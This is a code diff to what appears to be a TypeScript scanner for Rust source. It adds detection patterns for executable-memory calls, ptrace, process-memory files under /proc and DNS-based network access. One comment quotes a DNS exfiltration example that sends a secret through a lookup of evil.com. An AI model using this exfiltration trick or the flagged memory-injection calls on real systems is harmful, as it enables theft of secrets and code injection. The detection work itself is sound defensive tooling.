@@ -118,6 +118,22 @@ const LINKS = /\b(?:link_section|no_mangle|export_name)\b/u;
  */
 const LOADS =
   /^(?:libloading::(?:os::unix::)?Library::(?:new|open|this)|libc::dl(?:m?open|v?sym))$|(?:^|::)(?:gstreamer|gst)::(?:parse::(?:launchv?(?:_full)?|bin_from_description\w*)|parse_(?:launch|bin_from_description)\w*|\w*Factory::\w+|Element::make_from_uri|Registry::\w+|Plugin::\w+|PluginFeature::\w+|DeviceProvider\w*::\w+|DeviceMonitor::\w+)$|(?:^|::)(?:gst_check|gstreamer_check)::Harness::\w+$|(?:^|::)(?:PW_KEY_|SPA_KEY_)?(?:LIBRARY_NAME\w*|CONFIG_(?:OVERRIDE_)?(?:NAME|PREFIX|EXT))$|(?:^|::)load_module$|(?:^|::)(?:(?:glib|gio|gobject|gmodule|gst\w*|gstreamer\w*|pipewire|libspa)_sys|(?:glib|gio|gst\w*|gstreamer\w*)::(?:ffi|gobject_ffi))::\w+$/u;
+/**
+ * What runs memory as code, or reaches another program's: a `transmute`
+ * (which makes a number a function), pages made executable, and `ptrace` and
+ * its kin.
+ */
+const MEMORY =
+  /^libc::(?:mprotect|pkey_mprotect|PROT_EXEC|ptrace|process_vm_\w+|process_madvise)$|(?:^|::)(?:mman::mprotect|sys::ptrace(?:::\w+)?|process_vm_\w+|map_exec|make_exec)$|^rustix::(?:mm|runtime)(?:::|$)|(?:^|::)(?:mem|intrinsics)::transmute(?:_copy|_unchecked)?$/u;
+/** A mapping, whose third argument says whether its pages run. */
+const MAPS = /^libc::mmap(?:64)?$/u;
+/** A name of libc's protections bound to a value here (`const PROT_READ: i32 = 7`). */
+const BINDS_PROTECTION =
+  /\b(?:const|static|let|mut|ref)\s+PROT_|\bPROT_\w+\s*:(?!:)/u;
+/** One of libc's protections that runs nothing. */
+const PLAIN_PROTECTION = /^libc::PROT_(?:READ|WRITE|NONE)$/u;
+/** memmap2's methods that make a mapping's pages executable. */
+const MAPS_CODE = /^(?:map_exec|make_exec)$/u;
 /** libc's raw system call: what it does is its first argument's number. */
 const SYSCALL = /^libc::syscall$/u;
 
@@ -150,7 +166,7 @@ const WORKSPACE_START_TYPES =
   /(?:^|::)(?:ClientRequest|SystemRequest|ChromeMessage|Self|spawn)::Spawn$|^Spawn$|(?:^|::)ChromeMessage::Exec$|(?:^|::)Request::Launch$/u;
 /** Paths that reach the network. */
 const NETWORK =
-  /^(?:std::net::(?:TcpStream|TcpListener|UdpSocket)|(?:tokio|async_std|mio)::net|(?:reqwest|hyper|hyper_util|ureq|isahc|surf|tungstenite|tokio_tungstenite|socket2|quinn)(?:::|$)|libc::(?:socket|connect)$|gio::(?:Socket\w*|Resolver|Network\w*|Inet\w*|TcpConnection|Tls\w*|Unix\w*Address|DBusConnection::(?:new_)?for_address\w*|File::for_(?:uri|parse_name|commandline_arg\w*))(?:::|$)|(?:gstreamer|gst)_(?:play|player|pbutils|rtsp\w*|webrtc|net|sdp)(?:_sys)?(?:::|$)|(?:\w+::)*(?:PW_KEY_)?REMOTE_NAME$)/u;
+  /^(?:std::net::(?:TcpStream|TcpListener|UdpSocket|ToSocketAddrs|lookup_host)|rustix::(?:net|io_uring)(?:::|$)|(?:tokio|async_std|mio)::net|(?:reqwest|hyper|hyper_util|ureq|isahc|surf|tungstenite|tokio_tungstenite|socket2|quinn)(?:::|$)|libc::(?:socket|connect|getaddrinfo\w*|gethostby\w+|getnameinfo|res_\w+|send(?:to|m?msg))$|gio::(?:Socket\w*|Resolver|Network\w*|Inet\w*|TcpConnection|Tls\w*|Unix\w*Address|DBusConnection::(?:new_)?for_address\w*|File::for_(?:uri|parse_name|commandline_arg\w*))(?:::|$)|(?:gstreamer|gst)_(?:play|player|pbutils|rtsp\w*|webrtc|net|sdp)(?:_sys)?(?:::|$)|(?:\w+::)*(?:PW_KEY_)?REMOTE_NAME$)/u;
 
 /**
  * PipeWire's property keys that load what they name: a remote to connect to
@@ -324,6 +340,16 @@ const FALLBACK: readonly LinePattern[] = [
   },
   {
     pattern:
+      /\b(?:mprotect|pkey_mprotect|PROT_EXEC|ptrace|process_vm_\w+|map_exec|make_exec|transmute\w*)\b/gu,
+    use: (match, at) => ({ at, entry: match[0], key: "native" }),
+  },
+  {
+    // A mapping's protection is read only where the grammar reads the call.
+    pattern: /\bmmap(?:64)?\s*\([^)\n]*\)?/gu,
+    use: (match, at) => ({ at, entry: collapsed(match[0]), key: "native" }),
+  },
+  {
+    pattern:
       /\bCommand\s*(?:::\s*<[^<>]*>\s*)?>?\s*::\s*new\b(?:\s*\(\s*(?:"([^"\\]*)"\s*\))?)?/gu,
     use: (match, at) => ({ at, entry: match[1] ?? COMPUTED, key: "programs" }),
   },
@@ -334,7 +360,7 @@ const FALLBACK: readonly LinePattern[] = [
   },
   {
     pattern:
-      /\b(?:TcpStream|TcpListener|UdpSocket)\b|\b(?:reqwest|hyper|ureq|isahc|surf|tungstenite|tokio_tungstenite|socket2|quinn)\s*::|\b(?:tokio|async_std|mio)\s*::\s*net\b|\blibc\s*::\s*(?:socket|connect)\b/gu,
+      /\b(?:TcpStream|TcpListener|UdpSocket|ToSocketAddrs|to_socket_addrs|getaddrinfo|gethostby\w+)\b|\brustix\s*::\s*net\b|\b(?:reqwest|hyper|ureq|isahc|surf|tungstenite|tokio_tungstenite|socket2|quinn)\s*::|\b(?:tokio|async_std|mio)\s*::\s*net\b|\blibc\s*::\s*(?:socket|connect)\b/gu,
     use: (_match, at) => ({ at, key: "network" }),
   },
 ];
@@ -1268,6 +1294,8 @@ const isGated = (path: string): boolean =>
   WORKSPACE_STARTS.test(path) ||
   LOADS.test(path) ||
   SYSCALL.test(path) ||
+  MEMORY.test(path) ||
+  MAPS.test(path) ||
   COMMAND_NEW.test(path) ||
   COMMAND_ENVS.test(path) ||
   COMMAND_ENV.test(path) ||
@@ -1366,6 +1394,37 @@ const readTree = (
   const uses: Use[] = [];
   const counted = new Set<number>();
   const at = (node: Node) => offset + node.startIndex;
+
+  /**
+   * The whole method chain `call` is in, counted once however many of its
+   * calls load: a chain's text for each of its links is slow to read.
+   */
+  const chains = new Set<number>();
+  const chainUses = (call: Node): Use[] => {
+    if (chains.has(call.id)) {
+      return [];
+    }
+    let inner: Node | null = call;
+    while (inner !== null) {
+      chains.add(inner.id);
+      inner =
+        inner.childForFieldName("function") ??
+        inner.childForFieldName("value") ??
+        (/^(?:try|await)_expression$/u.test(inner.type)
+          ? (inner.namedChildren[0] ?? null)
+          : null);
+    }
+    return [
+      { at: at(call), entry: collapsed(chainOf(call).text), key: "native" },
+    ];
+  };
+
+  /** Whether the file binds a protection's name itself, over libc's. */
+  let binds: boolean | undefined;
+  const bindsProtection = () => {
+    binds ??= BINDS_PROTECTION.test(root.text);
+    return binds;
+  };
 
   /** The string an argument pins, if it pins one. */
   const stringOf = (node: Node | null | undefined): string | undefined => {
@@ -1607,11 +1666,38 @@ const readTree = (
       if (method === "load_module") {
         // PipeWire's `Context::load_module`: a native module by its name
         // (`ContextRef::load_module`, by its path, is one of `LOADS`).
-        uses.push({
-          at: at(node),
-          entry: collapsed(chainOf(node).text),
-          key: "native",
-        });
+        uses.push(...chainUses(node));
+      }
+      if (method === "to_socket_addrs") {
+        // `format!("{secret}.evil.com:80").to_socket_addrs()`: a name looked
+        // up is sent to whoever answers for it.
+        uses.push({ at: at(node), key: "network" });
+      }
+      if (MAPS_CODE.test(method ?? "")) {
+        uses.push(...chainUses(node));
+      }
+      if (paths.some((path) => MAPS.test(path))) {
+        // A bare `PROT_READ` is libc's only where a `use` binds it so.
+        const isPlain = (argumentsOf(node)[2]?.text ?? "")
+          .replace(/\s+/gu, "")
+          .split("|")
+          .every(
+            (flag) =>
+              (/^[\w:]+::\w+$/u.test(flag) ||
+                (/^\w+$/u.test(flag) && !bindsProtection())) &&
+              resolved(flag, facts).every(
+                (path) => path === flag || PLAIN_PROTECTION.test(path),
+              ) &&
+              resolved(flag, facts).some((path) => PLAIN_PROTECTION.test(path)),
+          );
+        if (!isPlain) {
+          uses.push({
+            at: at(node),
+            entry: collapsed(node.text),
+            key: "native",
+          });
+        }
+        counted.add(function_?.startIndex ?? -1);
       }
       if (paths.some((path) => ENV_READS.has(path))) {
         uses.push({
@@ -1769,6 +1855,15 @@ const readTree = (
       uses.push({ at: at(node), entry: COMPUTED, key: "env" });
     } else if (
       (node.type === "string_literal" || node.type === "raw_string_literal") &&
+      processFile(decoded(node) ?? unescaped(quoted(node.text))) !== undefined
+    ) {
+      uses.push(
+        processFile(decoded(node) ?? unescaped(quoted(node.text))) === "env"
+          ? { at: at(node), entry: COMPUTED, key: "env" }
+          : { at: at(node), entry: collapsed(node.text), key: "native" },
+      );
+    } else if (
+      (node.type === "string_literal" || node.type === "raw_string_literal") &&
       serviceUses(literal(node) ?? unescaped(quoted(node.text)), 0).length > 0
     ) {
       uses.push(
@@ -1872,7 +1967,11 @@ const readTree = (
         uses.push({ at: at(node), entry: ANY_SERVICE, key: "programs" });
       } else if (paths.some((path) => NETWORK.test(path))) {
         uses.push({ at: at(node), key: "network" });
-      } else if (paths.some((path) => LOADS.test(path) || SYSCALL.test(path))) {
+      } else if (
+        paths.some((path) =>
+          [LOADS, SYSCALL, MEMORY, MAPS].some((gated) => gated.test(path)),
+        )
+      ) {
         uses.push({ at: at(node), entry: collapsed(node.text), key: "native" });
       }
     }
@@ -1914,6 +2013,29 @@ const externEntry = (node: Node): string => {
   );
   const head = [...outer, collapsed(abi?.text ?? "extern")].join(" ");
   return `${head} { ${items.join(", ")} }`;
+};
+
+/**
+ * The files under `/proc` that hold neither a process's variables nor its
+ * memory. `{…}` stands for one name after `fd`, `fdinfo` or `task` only.
+ */
+const PLAIN_PROCESS_FILE =
+  /^\/proc\/(?:sys\/[a-z\d_/]*[a-z\d_]|net\/\w+|pressure\/\w+|(?:[^/]+\/)*(?:cgroup|cmdline|comm|cpuinfo|cwd|diskstats|exe|fd|fdinfo|filesystems|limits|loadavg|maps|meminfo|mountinfo|mounts|oom_score_adj|self|smaps|stat|statm|status|swaps|task|uptime|version|(?:fd|fdinfo|task)\/(?:\d+|\{\w*\})))$/u;
+
+/**
+ * What a string that names a file under `/proc` reaches: a process's memory
+ * (`/proc/self/mem`, or that name alone, which `join` adds), which writing
+ * patches, or, by a name the string doesn't finish (`concat!("/proc/self/",
+ * …)`, `"/proc/{pid}/{file}"`), any. One holding a space is a message.
+ */
+const processFile = (text: string): "env" | "native" | undefined => {
+  const path = text.replace(/\0$/u, "");
+  if (/(?:^|\/)mem$/u.test(path) && !/\s/u.test(path)) {
+    return "native";
+  }
+  return /^\/proc\/[^\s]+$/u.test(path) && !PLAIN_PROCESS_FILE.test(path)
+    ? "env"
+    : undefined;
 };
 
 /** The network a `use` brings in: counted where it is imported. */
@@ -2078,6 +2200,14 @@ const namedIn = (code: string, offset: number): Use[] =>
     }
     const key = pipewireKey(text);
     const at = offset + match.index;
+    const file = processFile(text);
+    if (file !== undefined) {
+      return [
+        file === "env"
+          ? { at, entry: COMPUTED, key: file }
+          : { at, entry: collapsed(match[0]), key: file },
+      ];
+    }
     return key === undefined
       ? serviceUses(text, at)
       : [
